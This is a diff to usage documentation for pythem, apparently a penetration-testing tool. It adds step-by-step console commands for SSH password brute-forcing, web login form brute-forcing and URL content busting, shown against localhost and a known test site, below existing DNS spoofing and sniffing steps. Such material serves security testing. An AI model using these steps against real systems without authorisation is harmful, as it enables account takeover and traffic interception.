@@ -54,3 +54,45 @@ pythem> dnsspoof start<br/>
 [+] DNS spoofing initialized<br/>
 pythem> sniff<br/>
 [+] Enter the filter: dns<br/>
+
+#SSH Brute-Force attack
+
+- commands:
+
+pythem> service ssh start<br/>
+pythem> set target<br/> 
+[+] Enter the target(s): 127.0.0.1<br/>
+pythem> set file<br/>
+[+] Enter the path to the file: word.txt<br/>
+pythem> brute-force ssh<br/>
+[+] Enter the username to bruteforce: anon123<br/>
+
+# Web page formulary brute-force
+
+(First get the source of the web page formulary and get the id= parameter of the login and password)<br />
+(Show the redirect results of the attempt so if goes to a different page may have worked.)<br />
+
+- commands:
+
+pythem> set target<br/>
+[+] Enter the target(s): http://127.0.0.1/<br/>
+pythem> set file<br/>
+[+] Enter the path to the file: word.txt<br/>
+pythem> brute-force webform<br/>
+[+] Brute-Form authentication initialized.<br/>
+
+[+] Enter the input id of the username box: vSIS_USUARIOID<br/>
+[+] Enter the input id of the password box: vSIS_USUARIOSENHA<br/>
+[+] Enter the username to brute-force the formulary: root<br/>
+
+#URL content buster
+
+- commands:
+
+pythem> set target<br/>
+[+] Enter the target(s): http://testphp.vulnweb.com/index.php?id=<br/>
+pythem> set file<br/>
+[+] Enter the path to the file: 1a100.txt<br/>
+pythem> brute-force url<br/>
+[+] Content URL bruter initialized.<br/>
+
